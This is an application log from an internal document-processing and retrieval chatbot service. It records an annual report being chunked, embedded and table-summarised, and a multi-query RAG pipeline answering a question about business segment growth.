+2026-04-03 09:11:35 - app.routers.content_generation - INFO - Generated 4 queries and consulted 4 sources
+2026-04-03 09:11:35 - app.routers.content_generation - INFO - Input tokens: 244930, Output tokens: 2469, Total cost: $0.554839
+2026-04-03 09:11:35 - root - INFO - Response: 200 user_id=medha.ganti@irisbusiness.com processing_time=41.6487s
+2026-04-03 09:15:10 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/process-document-intelligence user_id=yash.bohra@irisbusiness.com
+2026-04-03 09:15:15 - app.services.document_processor - INFO - DocumentProcessor initialized with base directory: /app/processed_docs
+2026-04-03 09:15:15 - app.routers.document_processing - INFO - Document processing started with generated document_id: 0ff962b8-30a4-4fdf-920d-d050f894f17d, store_images: False, session_id: None
+2026-04-03 09:15:15 - app.routers.document_processing - INFO - Processing file: Annual Report_TCE _04-03-2026.docx with document_id: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:15 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Starting document processing pipeline for 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:15 - app.services.token_tracker - INFO - Token tracking initialized for document: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Processing mode: dual_input (DOCX: Annual Report_TCE _04-03-2026.docx, PDF: Annual Report_TCE _04-03-2026.pdf)
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Created directory structure for 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Version for document_title=Annual Report TCE  04-03-2026 (user_id=yash.bohra@irisbusiness.com): max_ver=0 -> version=1
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Wrote DOCX to temp for processing: /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/temp/Annual Report_TCE _04-03-2026.docx
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Wrote PDF to temp for processing: /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/temp/Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:15 - app.services.document_processor - INFO - PDF detected, skipping conversion: Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Using provided PDF for processing: /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/temp/Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:15 - app.services.document_processor - INFO - PDF validation successful: 162 pages, 43926922 bytes
+2026-04-03 09:15:15 - app.services.document_processor - INFO - Enhanced table extraction from DOCX to CSV: Annual Report_TCE _04-03-2026.docx
+2026-04-03 09:15:15 - app.services.enhanced_table_processor - INFO - Enhanced table extraction from DOCX: Annual Report_TCE _04-03-2026.docx
+2026-04-03 09:15:16 - app.services.enhanced_table_processor - INFO - Table extraction completed: 28 final tables (0 merges performed from 28 processed)
+2026-04-03 09:15:16 - app.services.document_processor - INFO - Table extraction completed
+2026-04-03 09:15:16 - app.services.document_processor - INFO - Extracting text and high-fidelity images from PDF: Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:16 - app.services.document_processor - INFO - Processing 162 actual pages from PDF
+2026-04-03 09:15:17 - app.services.document_processor - INFO - PDF extraction completed: 162 pages processed, 0 real page images saved
+2026-04-03 09:15:17 - app.services.document_processor - INFO - Text/image extraction completed with stats: {'total_pages': 162, 'extracted_pages': 162, 'extracted_images': 0, 'source_format': 'pdf_high_fidelity'}
+2026-04-03 09:15:17 - app.services.document_processor - INFO - Extracting TOC from PDF: Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:17 - app.services.document_processor - INFO - No TOC found in PDF outline
+2026-04-03 09:15:20 - app.services.document_processor - INFO - TOC saved to /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/original/toc.json
+2026-04-03 09:15:20 - app.services.document_processor - INFO - Starting intelligent section-aware document chunking
+2026-04-03 09:15:20 - app.services.document_processor - INFO - Empty TOC file, proceeding without section awareness
+2026-04-03 09:15:20 - app.services.document_processor - INFO - Loaded TOC with 0 sections for section-aware chunking
+2026-04-03 09:15:20 - app.services.document_processor - INFO - Using in-memory page contents for chunking (162 pages)
+2026-04-03 09:15:21 - app.services.document_processor - INFO - Section-aware chunking completed: 268 chunks from 160 pages - Table: 153, Semantic: 50, List: 2, Single: 49, Sections: 0
+2026-04-03 09:15:21 - app.services.document_processor - INFO - 📋 Ignored 2 pages due to quality issues
+2026-04-03 09:15:21 - app.services.document_processor - INFO - Chunking completed with stats: {'chunks_created': 268, 'pages_processed': 162, 'total_words': 59090, 'average_chunk_size': 220, 'chunk_type_stats': {'semantic_chunk': 50, 'table_chunk': 153, 'list_chunk': 2, 'single_chunk': 49, 'word_split_chunk': 14}, 'section_aware': True, 'toc_sections_used': 0}
+2026-04-03 09:15:21 - app.services.document_processor - INFO - Starting vector embedding processing for document 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:21 - app.services.vector_service - INFO - Collection 'iris_doc_yash.bohra@irisbusiness.com' already exists
+2026-04-03 09:15:23 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:15:23 - app.services.vector_service - INFO - Deleted all points for document 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:23 - app.services.document_processor - INFO - Cleaned up existing vectors for document 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:23 - app.services.document_processor - INFO - Found 268 chunks to process
+2026-04-03 09:15:24 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:15:37 - app.services.vector_service - INFO - Successfully upserted 268 points for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in 3 batches
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Successfully created 268 embeddings for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in collection iris_doc_yash.bohra@irisbusiness.com
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Vector embedding processing completed with stats: {'embeddings_created': 268, 'chunks_processed': 268, 'document_title': 'Annual Report TCE  04-03-2026', 'collection_name': 'iris_doc_yash.bohra@irisbusiness.com', 'collection_stats': {'collection_name': 'iris_doc_yash.bohra@irisbusiness.com', 'collection_exists': True, 'vectors_count': 2224, 'indexed_vectors_count': 0, 'points_count': 2224, 'segments_count': 6, 'config': {'vector_size': 384, 'distance': 'Cosine'}}, 'embedding_model': 'Snowflake/snowflake-arctic-embed-s', 'embedding_dimension': 384}
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Starting table metadata extraction for document 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:38 - app.services.document_processor - INFO - DOCX: /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/temp/Annual Report_TCE _04-03-2026.docx, PDF: /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/temp/Annual Report_TCE _04-03-2026.pdf
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Optimized Table Matcher initialized
+2026-04-03 09:15:38 - app.services.table_metadata_extractor - INFO - Table Metadata Extractor initialized
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Extracted 24 tables from DOCX
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Step 2: Extracting PDF page content...
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Extracted content from 162 PDF pages
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Step 3: Matching DOCX tables to PDF pages...
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Matching 24 DOCX tables to 162 PDF pages
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Pre-processing 162 pages...
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Building BM25 index...
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Fitting TF-IDF vectorizer...
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Pre-processing complete!
+2026-04-03 09:15:38 - app.services.table_matcher - INFO - Successfully matched 24/24 tables
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Successfully matched 24/24 DOCX tables to pages
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Step 4: Extracting and storing metadata...
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Successfully extracted metadata for 24/24 matched tables
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Table metadata extraction completed with stats: {'metadata_extracted': 24, 'tables_matched': 24, 'docx_tables_extracted': 24}
+2026-04-03 09:15:38 - app.services.document_processor - INFO - Starting table summarization processing for document 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:39 - app.services.vector_service - INFO - Collection 'iris_tables_yash.bohra@irisbusiness.com' already exists
+2026-04-03 09:15:40 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Found 28 table CSV files to process
+2026-04-03 09:15:40 - app.services.document_processor - INFO - 📋 Skipped 4 tables with insufficient data (1 row or 1 column)
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Dynamic batch sizing: avg_chars_per_table=1773, avg_tokens_per_table=443, batch_size=9
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Processing 3 batches of tables (batch_size=9, model=gpt-4.1)
+2026-04-03 09:15:40 - app.services.table_metadata_extractor - INFO - Table Metadata Extractor initialized
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Processing 3 batches with max 30 concurrent requests
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Processing batch 1/3 with 9 tables
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Processing batch 2/3 with 9 tables
+2026-04-03 09:15:40 - app.services.document_processor - INFO - Processing batch 3/3 with 6 tables
+2026-04-03 09:15:46 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 4418, Output: 420, Total: 4838, Cost: $0.012196
+2026-04-03 09:15:48 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 5061, Output: 558, Total: 5619, Cost: $0.014586
+2026-04-03 09:15:49 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 6195, Output: 623, Total: 6818, Cost: $0.017374
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Parallel processing completed: 3/3 batches processed, 24 summaries created, 0 errors
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Table metadata saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/table_metadata.json (24 tables)
+2026-04-03 09:15:52 - app.services.document_processor - INFO - LLM batch responses saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/llm_batch_responses.json (3 responses)
+2026-04-03 09:15:52 - app.services.document_processor - INFO - ✅ Table summarization completed: 24/24 summaries created
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Table summarization completed with stats: {'tables_processed': 24, 'summaries_created': 24, 'batches_processed': 3, 'tables_skipped': 4, 'table_collection_name': 'iris_tables_yash.bohra@irisbusiness.com', 'collection_stats': {'collection_name': 'iris_tables_yash.bohra@irisbusiness.com', 'collection_exists': True, 'vectors_count': 946, 'indexed_vectors_count': 0, 'points_count': 946, 'segments_count': 6, 'config': {'vector_size': 384, 'distance': 'Cosine'}}, 'llm_model': 'gpt-4.1', 'batch_size_used': 9}
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Document processing completed - ready for semantic search queries
+2026-04-03 09:15:52 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/token_usage.json
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Document processing completed successfully for 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:52 - app.services.document_processor - INFO - Document metadata saved to /app/processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/metadata.json
+2026-04-03 09:15:52 - app.routers.document_processing - INFO - Document processing completed successfully for document_id: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:15:52 - root - INFO - Response: 200 user_id=yash.bohra@irisbusiness.com processing_time=41.7424s
+2026-04-03 09:21:26 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/content-generation/generate user_id=medha.ganti@irisbusiness.com
+2026-04-03 09:21:26 - app.routers.content_generation - INFO - Received content generation request for document 0f8765e8-06de-4721-a5e2-b798da51fcb5, conversation_id: 6a7e26c7-332a-4309-b0d4-77e291db2003
+2026-04-03 09:21:26 - app.routers.content_generation - INFO - Content request: in under 25 words, write how the CEO would say it, about which segments grew the most and which the company is expecting the most from
+2026-04-03 09:21:26 - app.routers.content_generation - INFO - Using provided conversation_id: 6a7e26c7-332a-4309-b0d4-77e291db2003
+2026-04-03 09:21:27 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 09:21:27 - app.services.content_generation - INFO - Starting content generation for document 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:21:28 - app.services.content_generation - INFO - Generated 3 search queries via function calling
+2026-04-03 09:21:28 - app.services.content_generation - INFO - Executing 3 queries in parallel (max 3 concurrent)
+2026-04-03 09:21:28 - app.services.content_generation - INFO - Executing query 1: Segment growth performance in latest reporting period
+2026-04-03 09:21:28 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: Segment growth performance in latest reporting period
+2026-04-03 09:21:28 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:21:28 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:21:28 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:21:28 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3796, Output: 35, Total: 3831, Cost: $0.007872
+2026-04-03 09:21:28 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:21:28 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:21:28 - app.services.chatbot - INFO - Function call arguments: {'query': 'segment growth performance in latest reporting period', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:21:28 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'segment growth performance in latest reporting period', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:21:28 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment growth performance in latest reporting period...'
+2026-04-03 09:21:28 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:21:29 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:30 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:30 - app.services.content_generation - INFO - Executing query 2: CEO comments on segment growth and expectations
+2026-04-03 09:21:30 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: CEO comments on segment growth and expectations
+2026-04-03 09:21:30 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:21:30 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:21:30 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:21:31 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3796, Output: 39, Total: 3835, Cost: $0.007904
+2026-04-03 09:21:31 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:21:31 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:21:31 - app.services.chatbot - INFO - Function call arguments: {'query': 'CEO comments on segment growth and expectations', 'data_category': 'consolidated', 'chunk_types': ['semantic_chunk', 'table_chunk']}
+2026-04-03 09:21:31 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'CEO comments on segment growth and expectations', 'data_category': 'consolidated', 'chunk_types': ['semantic_chunk', 'table_chunk']}
+2026-04-03 09:21:31 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO comments on segment growth and expectations...'
+2026-04-03 09:21:31 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:33 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:33 - app.services.content_generation - INFO - Executing query 3: Segments with highest growth rates in recent financial results
+2026-04-03 09:21:33 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: Segments with highest growth rates in recent financial results
+2026-04-03 09:21:33 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:21:33 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:21:33 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:21:34 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3799, Output: 29, Total: 3828, Cost: $0.007830
+2026-04-03 09:21:34 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:21:34 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:21:34 - app.services.chatbot - INFO - Function call arguments: {'query': 'segment growth rates in recent financial results', 'data_category': 'consolidated'}
+2026-04-03 09:21:34 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'segment growth rates in recent financial results', 'data_category': 'consolidated'}
+2026-04-03 09:21:34 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment growth rates in recent financial results...'
+2026-04-03 09:21:34 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:21:34 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:35 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Qdrant vector search took 0.222 seconds
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Vector search found 50 results for query: 'CEO comments on segment growth and expectations...' (total: 2.884s)
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:21:36 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'CEO comments on segment growth and expectations...'
+2026-04-03 09:21:36 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Qdrant vector search took 0.082 seconds
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Vector search found 50 results for query: 'segment growth rates in recent financial results...' (total: 0.359s)
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:21:36 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'segment growth rates in recent financial results...'
+2026-04-03 09:21:36 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Qdrant vector search took 0.082 seconds
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Vector search found 50 results for query: 'segment growth performance in latest reporting per...' (total: 5.674s)
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:21:36 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:21:36 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:21:36 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'segment growth performance in latest reporting per...'
+2026-04-03 09:21:36 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:21:43 - app.services.reranking - INFO - Reranking computation took 7.126 seconds
+2026-04-03 09:21:43 - app.services.reranking - INFO - Reranking completed in 7.127 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:21:43 - app.services.reranking - INFO - Rank improvements: #27→#1, #38→#2, #18→#3
+2026-04-03 09:21:43 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 7.127s)
+2026-04-03 09:21:43 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:21:43 - app.services.retrieval - INFO - Semantic search completed in 14.52 seconds
+2026-04-03 09:21:43 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment growth performance in latest reporting period...'
+2026-04-03 09:21:43 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:45 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:45 - app.services.reranking - INFO - Reranking computation took 8.829 seconds
+2026-04-03 09:21:45 - app.services.reranking - INFO - Reranking completed in 8.829 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:21:45 - app.services.reranking - INFO - Rank improvements: #23→#1, #6→#2, #32→#3
+2026-04-03 09:21:45 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 8.830s)
+2026-04-03 09:21:45 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:21:45 - app.services.retrieval - INFO - Semantic search completed in 10.91 seconds
+2026-04-03 09:21:45 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment growth rates in recent financial results...'
+2026-04-03 09:21:45 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:46 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:46 - app.services.reranking - INFO - Reranking computation took 10.398 seconds
+2026-04-03 09:21:46 - app.services.reranking - INFO - Reranking completed in 10.398 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:21:46 - app.services.reranking - INFO - Rank improvements: #40→#1, #8→#2, #25→#3
+2026-04-03 09:21:46 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 10.398s)
+2026-04-03 09:21:46 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:21:46 - app.services.retrieval - INFO - Semantic search completed in 14.99 seconds
+2026-04-03 09:21:46 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO comments on segment growth and expectations...'
+2026-04-03 09:21:46 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:21:47 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:21:48 - app.services.vector_service - INFO - Qdrant vector search took 0.071 seconds
+2026-04-03 09:21:48 - app.services.vector_service - INFO - Vector search found 1 results for query: 'segment growth performance in latest reporting per...' (total: 3.250s)
+2026-04-03 09:21:48 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:21:48 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:21:48 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
+2026-04-03 09:21:48 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 1 results to LLM
+2026-04-03 09:21:48 - app.services.retrieval - INFO - Table search completed in 4.87 seconds
+2026-04-03 09:21:48 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 1 tables
+2026-04-03 09:21:50 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 22943, Output: 106, Total: 23049, Cost: $0.046734
+2026-04-03 09:21:50 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"yes","remove_old_context_fully":"no","feedback":"The search did not return any segment-wise growth or performance data for the latest reporting period. Retrieve explicit segment breakdowns (financials or performance) for the most recent year, such as revenue and growth by business line (e.g., IT Services, Engineering, Products, etc.), ideally from core financial tables or management discussion sections. If available, look for tables titled 'Segment Information', 'Business Segment Results', or similar.","final_answer":null}
+2026-04-03 09:21:50 - app.services.chatbot - INFO - Evaluate and respond result: continue=yes, remove_old_context_fully=no
+2026-04-03 09:21:50 - app.services.chatbot - INFO - Continuing to iteration 2 with feedback: The search did not return any segment-wise growth or performance data for the latest reporting period. Retrieve explicit segment breakdowns (financials or performance) for the most recent year, such as revenue and growth by business line (e.g., IT Services, Engineering, Products, etc.), ideally from core financial tables or management discussion sections. If available, look for tables titled 'Segment Information', 'Business Segment Results', or similar.
+2026-04-03 09:21:50 - app.services.chatbot - INFO - LLM iteration 2
+2026-04-03 09:21:55 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 24943, Output: 468, Total: 25411, Cost: $0.053630
+2026-04-03 09:21:55 - app.services.chatbot - INFO - LLM response (iteration 2): Segment growth and performance for the latest reporting period:
+
+The document provides strong indicators of segment performance and business growth, but does not display a single table explicitly titled 'Segment Information' or 'Business Segment Results' with granular financial data for segments like IT Services, Engineering, or Products in the consolidated results. However, the management discussion and performance highlights cover segment-related growth and business lines:
+
+Key findings for the latest reporting period (FY ended 31 March 2025):
+
+- Consolidated revenue: $13.8 billion, YoY growth of 4.7% in constant currency. (Source: Page 110)
+- EBIT: $2.5 billion, YoY increase of 4.7%
+- Net Income (NI): $2 billion, YoY increase of 7.6%
+- The company highlights “fastest service revenue growth among peers for the last 3 years” and notes leadership in differentiated IT Services, Engineering/R&D Services, and Products (HCLSoftware).
+- Segment growth drivers: Data and AI, enterprise business applications, and cloud are specifically identified as key market opportunities advancing segmental growth. (Source: Page 115)
+- Over the past decade, the business achieved a CAGR of 10% in constant currency, consistently outperforming the industry.
+
+Management explicitly states ongoing expansion in each of its main segments, particularly IT and Business Services (ITBS), Engineering and R&D Services (ERS), and HCLSoftware (Products), aligning growth with market trends:
+
+- IT and Business Services segment is noted as a key growth driver, benefiting from rapid client adoption of AI and cloud computing.
+- Engineering and R&D Services segment leverages the company’s deep engineering pedigree and partnerships.
+- HCLSoftware segment (Products) continues to develop offerings and pursue opportunities aligned with client spend and emerging technology trends.
+
+While granular segment revenue or growth percentages are not disclosed in this search result, the overall business is growing robustly with highlighted strength across IT Services, Engineering, and Products—and specific focus on Data, AI, and Cloud as growth leaders.
+
+If you need precise segment-wise revenue for ITBS, ERS, HCLSoftware, or region-wise breakout, it may be located in the Management Discussion and Analysis or a deeper financial notes section. Let me know if you want further targeted searching there.
+2026-04-03 09:21:55 - app.services.chatbot - INFO - No tool calls, so final answer is the message content
+2026-04-03 09:21:55 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0f8765e8-06de-4721-a5e2-b798da51fcb5/token_usage.json
+2026-04-03 09:21:55 - app.services.chatbot - INFO - Extracted metadata for 20 unique sources
+2026-04-03 09:21:55 - app.services.vector_service - INFO - Qdrant vector search took 0.232 seconds
+2026-04-03 09:21:55 - app.services.vector_service - INFO - Vector search found 1 results for query: 'CEO comments on segment growth and expectations...' (total: 7.440s)
+2026-04-03 09:21:55 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:21:55 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:21:55 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
+2026-04-03 09:21:55 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 1 results to LLM
+2026-04-03 09:21:55 - app.services.retrieval - INFO - Table search completed in 8.90 seconds
+2026-04-03 09:21:55 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 1 tables
+2026-04-03 09:21:58 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 22478, Output: 229, Total: 22707, Cost: $0.046788
